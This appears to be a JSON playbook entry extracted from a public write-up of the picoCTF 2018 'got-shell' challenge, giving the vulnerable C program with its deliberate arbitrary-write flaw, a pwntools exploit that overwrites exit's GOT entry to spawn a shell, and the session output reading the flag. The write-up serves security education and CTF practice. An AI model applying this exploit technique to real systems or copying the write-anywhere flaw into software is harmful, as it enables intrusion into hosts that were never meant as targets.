@@ -1,0 +1,167 @@
+{
+  "id": "dvd848-ctfs-c006c7dfec4f",
+  "technique_id": "TECH-CD67CCEBFFE24C72",
+  "name": "got-shell",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you authenticate to this service and get the flag?",
+  "concept": "Can you authenticate to this service and get the flag?",
+  "objective": "Reproduce the documented solution for got-shell and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/got-shell.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/got-shell.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:36.714823+00:00",
+    "content_sha256": "2b59d06dc1d087084b9e76486abbd4f478d7de257d1010d0066fb2a491e09679",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "89eda2d6bbfb9c2ef2cc7ee6bfb84cf1afeb77784819b82226057863ef010bc5",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 11)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/got-shell.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/got-shell.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:36.714856+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "got-shell",
+      "mitigations",
+      "picoCTF"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you authenticate to this service and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nvoid win() {\n  system(\"/bin/sh\");\n}\n\nint main(int argc, char **argv) {\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n\n  char buf[256];\n  \n  unsigned int address;\n  unsigned int value;\n\n  puts(\"I'll let you write one 4 byte value to memory. Where would you like to write this 4 byte value?\");\n\n  scanf(\"%x\", &address);\n\n  sprintf(buf, \"Okay, now what value would you like to write to 0x%x\", address);\n  puts(buf);\n  \n  scanf(\"%x\", &value);\n\n  sprintf(buf, \"Okay, writing 0x%x to 0x%x\", value, address);\n  puts(buf);\n\n  *(unsigned int *)address = value;\n\n  puts(\"Okay, exiting now...\\n\");\n  exit(1);\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program kindly allows us to write an arbitrary DWORD to an arbitrary address. With this write, we are supposed to be able to access the flag. Luckily, we have a function (win()) that when called, will give us a shell. So, we just need to find a way to call it. To do that, we'll override the .got.plt entry for exit with the address of win. Then, when the program wants to call exit, it will jump to the the overridden entry and execute win instead. A good explanation about what is the .got.plt",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nPROGRAM = \"./auth\"\n\ne = ELF(PROGRAM)\n\nr = remote(\"2018shell3.picoctf.com\", 54664)\nlog.info(\"Address of 'exit' .got.plt entry: {}\".format(hex(e.got['exit'])))\nlog.info(\"Address of 'win': {}\".format(hex(e.symbols['win'])))\nr.sendlineafter(\"Where would you like to write this 4 byte value?\", hex(e.got['exit']))\nprint r.recvline()\nr.sendline(hex(e.symbols['win']))\n\nr.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/got-shell# python exploit.py\n[*] '/media/sf_CTFs/pico/got-shell/auth'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Opening connection to 2018shell3.picoctf.com on port 54664: Done\n[*] Address of 'exit' .got.plt entry: 0x804a014\n[*] Address of 'win': 0x804854b\n\n[*] Switching to interactive mode\nOkay, now what value would you like to write to 0x804a014\nOkay, writing 0x804854b to 0x804a014\nOkay, exiting now...\n\n$ ls\nauth\nauth.c\nflag.txt\nxinet_startup.sh\n$ cat flag.txt\n<REDACTED_FLAG>\n$ exit\ntimeout: the monitored command dumped core\n[*] Got EOF while reading in interactive\n$\n$\n[*] Closed connection to 2018shell3.picoctf.com port 54664\n[*] Got EOF while sending in interactive",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you authenticate to this service and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nvoid win() {\n  system(\"/bin/sh\");\n}\n\nint main(int argc, char **argv) {\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n\n  char buf[256];\n  \n  unsigned int address;\n  unsigned int value;\n\n  puts(\"I'll let you write one 4 byte value to memory. Where would you like to write this 4 byte value?\");\n\n  scanf(\"%x\", &address);\n\n  sprintf(buf, \"Okay, now what value would you like to write to 0x%x\", address);\n  puts(buf);\n  \n  scanf(\"%x\", &value);\n\n  sprintf(buf, \"Okay, writing 0x%x to 0x%x\", value, address);\n  puts(buf);\n\n  *(unsigned int *)address = value;\n\n  puts(\"Okay, exiting now...\\n\");\n  exit(1);\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program kindly allows us to write an arbitrary DWORD to an arbitrary address. With this write, we are supposed to be able to access the flag. Luckily, we have a function (win()) that when called, will give us a shell. So, we just need to find a way to call it. To do that, we'll override the .got.plt entry for exit with the address of win. Then, when the program wants to call exit, it will jump to the the overridden entry and execute win instead. A good explanation about what is the .got.plt",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nPROGRAM = \"./auth\"\n\ne = ELF(PROGRAM)\n\nr = remote(\"2018shell3.picoctf.com\", 54664)\nlog.info(\"Address of 'exit' .got.plt entry: {}\".format(hex(e.got['exit'])))\nlog.info(\"Address of 'win': {}\".format(hex(e.symbols['win'])))\nr.sendlineafter(\"Where would you like to write this 4 byte value?\", hex(e.got['exit']))\nprint r.recvline()\nr.sendline(hex(e.symbols['win']))\n\nr.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/got-shell# python exploit.py\n[*] '/media/sf_CTFs/pico/got-shell/auth'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Opening connection to 2018shell3.picoctf.com on port 54664: Done\n[*] Address of 'exit' .got.plt entry: 0x804a014\n[*] Address of 'win': 0x804854b\n\n[*] Switching to interactive mode\nOkay, now what value would you like to write to 0x804a014\nOkay, writing 0x804854b to 0x804a014\nOkay, exiting now...\n\n$ ls\nauth\nauth.c\nflag.txt\nxinet_startup.sh\n$ cat flag.txt\n<REDACTED_FLAG>\n$ exit\ntimeout: the monitored command dumped core\n[*] Got EOF while reading in interactive\n$\n$\n[*] Closed connection to 2018shell3.picoctf.com port 54664\n[*] Got EOF while sending in interactive",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:37.120062+00:00",
+  "updated_at": "2026-11-26T14:20:05.328783+00:00"
+}
